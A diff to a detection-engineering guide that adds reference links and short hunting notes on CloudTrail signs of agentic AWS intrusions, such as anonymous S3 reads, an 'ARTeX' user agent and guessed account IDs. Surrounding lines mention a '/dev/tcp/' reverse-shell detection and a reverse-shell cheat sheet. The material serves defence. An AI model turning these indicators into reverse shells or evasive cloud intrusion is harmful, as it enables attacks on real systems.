 - [ATT&CK T1048.003: Exfiltration Over Unencrypted Non-C2 Protocol](https://attack.mitre.org/techniques/T1048/003/)
+- [Unit 42: Understanding DNS Tunneling Traffic in the Wild](https://unit42.paloaltonetworks.com/dns-tunneling-in-the-wild/)
+- [Unit 42: Uncovering New Campaigns from Daily Tunneling Detection](https://unit42.paloaltonetworks.com/detecting-dns-tunneling-campaigns/)
 
 
 # Group by identity
@@ -22598,6 +22887,8 @@ Read the alert's access key prefix first. AWS documents `AKIA` as the prefix of 
 
 Attackers without agent tooling spread one key across addresses too. In Datadog's [attacker doth persist too much](https://securitylabs.datadoghq.com/articles/tales-from-the-cloud-trenches-the-attacker-doth-persist-too-much/) case, a leaked `AKIA` key in an organization management account was used from five distinct IP addresses within 150 minutes, and the attacker then built persistence in Identity Center and Lambda. A per-identity count of distinct `sourceIPAddress` values over that window groups those five addresses under one ARN, where a per-IP count splits them into five sources.
 
+Anonymous S3 reads carry no ARN to group on. Each session in Datadog's [ARTEX sightings](https://securitylabs.datadoghq.com/articles/artex-agentic-attacks-aws-environments/) opened with unauthenticated `GetObject` and `ListObjects` calls, which CloudTrail records with a `userIdentity.type` of `AWSAccount` and an `accountId` of `anonymous`. Group those by bucket and source address, and turn on S3 data events for the buckets, or CloudTrail won't record them.
+
 ## Testing the rule
 
 Run the ten read-only calls below within five minutes, from a role that isn't in your filter file. Each has a different `eventName`.
@@ -22638,6 +22929,7 @@ The public rules below match single events. None of them counts enumeration per 
 - [Sigma correlation rules specification](https://github.com/SigmaHQ/sigma-specification/blob/main/specification/sigma-correlation-rules-specification.md)
 - [Datadog Security Labs: The attacker doth persist too much, methinks](https://securitylabs.datadoghq.com/articles/tales-from-the-cloud-trenches-the-attacker-doth-persist-too-much/)
 - [AWS: IAM unique ID prefixes](https://github.com/awsdocs/iam-user-guide/blob/main/doc_source/reference_identifiers.md)
+- [Datadog Security Labs: On the hunt for ARTEX, understanding agentic attacks in AWS environments](https://securitylabs.datadoghq.com/articles/artex-agentic-attacks-aws-environments/)
 
 
 # CloudTrail and GuardDuty tampering
@@ -23075,6 +23367,7 @@ Invoke-AtomicTest T1609 -TestGuids $guid -Cleanup
 - [Microsoft MSRC: Azure Kubernetes Service threat hunting](https://www.microsoft.com/en-us/msrc/blog/2023/03/azure-kubernetes-service-aks-threat-hunting)
 - [Elastic: Kubernetes API Server Proxying Request to Kubelet rule](https://github.com/elastic/detection-rules/blob/main/rules/integrations/kubernetes/privilege_escalation_api_proxy_to_node.toml)
 - [Graham Helton: nodes/proxy GET to remote code execution](https://grahamhelton.com/blog/nodes-proxy-rce)
+- [Unit 42: Understanding Current Threats to Kubernetes Environments](https://unit42.paloaltonetworks.com/modern-kubernetes-threats/)
 
 
 # IAM user backdoors
@@ -24372,6 +24665,8 @@ Test the federation rule in a spare tenant. Changing a live domain locks its use
 - [Microsoft: AD FS troubleshooting, events and logging](https://learn.microsoft.com/en-us/windows-server/identity/ad-fs/troubleshooting/ad-fs-tshoot-logging)
 - [ASD: Detecting and mitigating Active Directory compromises](https://www.cyber.gov.au/business-government/detecting-responding-to-threats/detecting-and-mitigating-active-directory-compromises)
 - [ATT&CK T1606.002: SAML Tokens](https://attack.mitre.org/techniques/T1606/002/)
+- [Mandiant: Recovering Active ADFS Signing Keys via Machine DPAPI](https://cloud.google.com/blog/topics/threat-intelligence/recovering-active-adfs-signing-keys-machine-dpapi/)
+- [Splunk: Golden SAML, SolarWinds Continued](https://www.splunk.com/en_us/blog/security/a-golden-saml-journey-solarwinds-continued.html)
 
 
 # Cron and systemd timers
@@ -25056,6 +25351,7 @@ The process rule should alert on the `/dev/tcp/` command line. The network rule 
 - [ATT&CK T1059.004: Unix Shell](https://attack.mitre.org/techniques/T1059/004/)
 - [Microsoft: How threat actors are weaponizing GSocket for stealthy C2](https://www.microsoft.com/en-us/security/blog/2026/11/11/global-socket-how-threat-actors-weaponizing-gsocket-stealthy-c2/)
 - [InternalAllTheThings: Reverse shell cheat sheet](https://github.com/swisskyrepo/InternalAllTheThings/blob/main/docs/cheatsheets/shell-reverse-cheatsheet.md)
+- [Sysdig: Hunting reverse shells, how the Sysdig Threat Research Team builds smarter detection rules](https://www.sysdig.com/blog/hunting-reverse-shells-how-the-sysdig-threat-research-team-builds-smarter-detection-rules)
 
 
 # LD_PRELOAD rootkits
@@ -25264,6 +25560,7 @@ If the first line created the file, remove it afterwards. The Atomic Red Team te
 - [Elastic: Unusual Preload Environment Variable Process Execution](https://github.com/elastic/detection-rules/blob/main/rules/linux/defense_evasion_unusual_preload_env_vars.toml)
 - [Intezer: OrBit, a new undetected Linux threat](https://www.intezer.com/blog/incident-response/orbit-new-undetected-linux-threat/)
 - [BlackBerry: Symbiote, a new nearly impossible to detect Linux threat](https://blogs.blackberry.com/en/2022/06/symbiote-a-new-nearly-impossible-to-detect-linux-threat)
+- [Wiz: Linux rootkits explained, Part 1: Dynamic linker hijacking](https://www.wiz.io/blog/linux-rootkits-explained-part-1-dynamic-linker-hijacking)
 
 
 # Container escapes
@@ -25468,6 +25765,7 @@ SigmaHQ has no host-side rule for the flags on this page. Its two escape rules r
 - [GitHub advisory: runc container breakout through process.cwd and leaked fds](https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2024/01/GHSA-xr7r-f8xq-vfvv/GHSA-xr7r-f8xq-vfvv.json)
 - [CVE Program: CVE-2022-0492, cgroup v1 release_agent](https://github.com/CVEProject/cvelistV5/blob/main/cves/2022/0xxx/CVE-2022-0492.json)
 - [ATT&CK T1611: Escape to Host](https://attack.mitre.org/techniques/T1611/)
+- [Datadog Security Labs: Escaping containers using the Dirty Pipe vulnerability](https://securitylabs.datadoghq.com/articles/dirty-pipe-container-escape-poc/)
 
 
 # Machine-speed sessions
@@ -25904,6 +26202,8 @@ When the banner rule fires, pull authentication failures from the same host and 
 
 Cloud keys on the banner host need the per-identity count from [group by identity](https://detection.studio/docs/deeper/identity-grouping). Google's [GTIG AI Threat Tracker](https://cloud.google.com/blog/topics/threat-intelligence/agentic-threat-activity-crosses-a-significant-threshold) from November 2026 lists one credential reused from many IP addresses that share a user agent as an LLMJacking sign. It also says these frameworks trade stealth for velocity and rely on recognizable identifiers, and names CyberStrikeAI, HexStrike AI and PentAGI among them.
 
+Some agents name themselves in CloudTrail. Datadog found Cognito `SignUp` calls with the user agent `Mozilla/5.0 ARTeX` in its [ARTEX hunt](https://securitylabs.datadoghq.com/articles/artex-agentic-attacks-aws-environments/), mixed with calls from the same activity that used `curl` or a browser string. Treat the user agent as a first pivot to the source address.
+
 ## Testing the rule
 
 Print five banners from separate shells. That reaches the correlation's threshold on one host.
@@ -25932,6 +26232,7 @@ Public Sigma rules cover the commands an agent sends inside its banners, and the
 - [ATT&CK T1059.004: Unix Shell](https://attack.mitre.org/techniques/T1059/004/)
 - [Anthropic: Disrupting the first reported AI-orchestrated cyber espionage campaign](https://www.anthropic.com/news/disrupting-AI-espionage)
 - [Google Threat Intelligence: Agentic threat activity crosses a significant threshold](https://cloud.google.com/blog/topics/threat-intelligence/agentic-threat-activity-crosses-a-significant-threshold)
+- [Datadog Security Labs: On the hunt for ARTEX, understanding agentic attacks in AWS environments](https://securitylabs.datadoghq.com/articles/artex-agentic-attacks-aws-environments/)
 
 
 # Hallucination tells
@@ -26109,6 +26410,8 @@ Malware that asks a model for its next command produces different command lines 
 
 A file write rule on `%TEMP%\thinking_robot_log.txt` is a cheap way to catch PROMPTFLUX, which logs model responses there according to the same report. Later samples can change the name.
 
+Guessed AWS account IDs show up in CloudTrail. In an intrusion that [Sysdig](https://www.sysdig.com/blog/ai-assisted-cloud-intrusion-achieves-admin-access-in-8-minutes) attributes to an LLM-assisted attacker, the `AssumeRole` calls included the accounts `123456789012` and `210987654321`, which were outside the victim's organization. Hunt for failed `AssumeRole` calls from your principals to account IDs you don't own.
+
 ## Testing the rules
 
 Try to log on with a made-up name, and give the domain controller's IP address instead of its name. The address makes Windows use NTLM and write event 4776.
@@ -26142,6 +26445,7 @@ Public rules for this tell are rare. The closest ones look for unknown account n
 - [PostgreSQL: jsonlog.c field names](https://github.com/postgres/postgres/blob/master/src/backend/utils/error/jsonlog.c)
 - [Debian sources: bash_command_not_found](https://sources.debian.org/src/command-not-found/23.04.0-3/bash_command_not_found)
 - [Google Threat Intelligence Group: Advances in threat actor usage of AI tools](https://cloud.google.com/blog/topics/threat-intelligence/threat-actor-usage-of-ai-tools)
+- [Sysdig: AI-assisted cloud intrusion achieves admin access in 8 minutes](https://www.sysdig.com/blog/ai-assisted-cloud-intrusion-achieves-admin-access-in-8-minutes)
 
 
 # Volt Typhoon living off the land
@@ -26719,6 +27023,7 @@ In step 4, `<EXO>` is Exchange Online's app ID `00000002-0000-0ff1-ce00-00000000
 - [Splunk: O365 FullAccessAsApp Permission Assigned](https://github.com/splunk/security_content/blob/develop/detections/cloud/o365_fullaccessasapp_permission_assigned.yml)
 - [Splunk: O365 Multiple Mailboxes Accessed via API](https://github.com/splunk/security_content/blob/develop/detections/cloud/o365_multiple_mailboxes_accessed_via_api.yml)
 - [ATT&CK T1098.003: Additional Cloud Roles](https://attack.mitre.org/techniques/T1098/003/)
+- [Wiz: Midnight Blizzard breach, analysis and best practices](https://www.wiz.io/blog/midnight-blizzard-microsoft-breach-analysis-and-best-practices)
 
 
 # Kerberos delegation abuse
@@ -26981,6 +27286,7 @@ filter:
 - [Netwrix: Resource-based constrained delegation abuse](https://netwrix.com/en/resources/blog/resource-based-constrained-delegation-abuse/)
 - [Elastic: Service Creation via Local Kerberos Authentication](https://github.com/elastic/detection-rules/blob/main/rules/windows/privilege_escalation_krbrelayup_service_creation.toml)
 - [ATT&CK T1558: Steal or Forge Kerberos Tickets](https://attack.mitre.org/techniques/T1558/)
+- [TrustedSec: A Hitch-hacker's Guide to DACL-Based Detections, Part 1A](https://trustedsec.com/blog/a-hitchhackers-guide-to-dacl-based-detections-part-1-a)
 
 
 # Configuration Manager abuse
@@ -27220,6 +27526,7 @@ SharpSCCM and SharpDPAPI are compiled tools and leave no script block. Treat thi
 - [Chris Thompson: Coercing NTLM authentication from SCCM servers](https://posts.specterops.io/coercing-ntlm-authentication-from-sccm-e6e23ea8260a)
 - [Adam Chester: Unobfuscating network access accounts](https://blog.xpnsec.com/unobfuscating-network-access-accounts/)
 - [ATT&CK T1072: Software Deployment Tools](https://attack.mitre.org/techniques/T1072/)
+- [SpecterOps: Lateral Movement without Lateral Movement, CMPivot through ConfigMgr](https://specterops.io/blog/2023/11/07/lateral-movement-without-lateral-movement-brought-to-you-by-configmgr/)
 
 
 # ESXi ransomware
@@ -27502,6 +27809,7 @@ Copy the detection logic of the ESXCLI rules below onto your `esxi_shell` logsou
 - [Broadcom: Auditing ESXi Shell logins and commands](https://knowledge.broadcom.com/external/article/321910/auditing-esxi-shell-logins-and-commands.html)
 - [Broadcom: Location and contents of ESXi log files](https://knowledge.broadcom.com/external/article/306962)
 - [ATT&CK T1486: Data Encrypted for Impact](https://attack.mitre.org/techniques/T1486/)
+- [TrustedSec: ESXiArgs, the code behind the ransomware](https://trustedsec.com/blog/esxiargs-the-code-behind-the-ransomware)
 
 
 # Service creation over ntsvcs
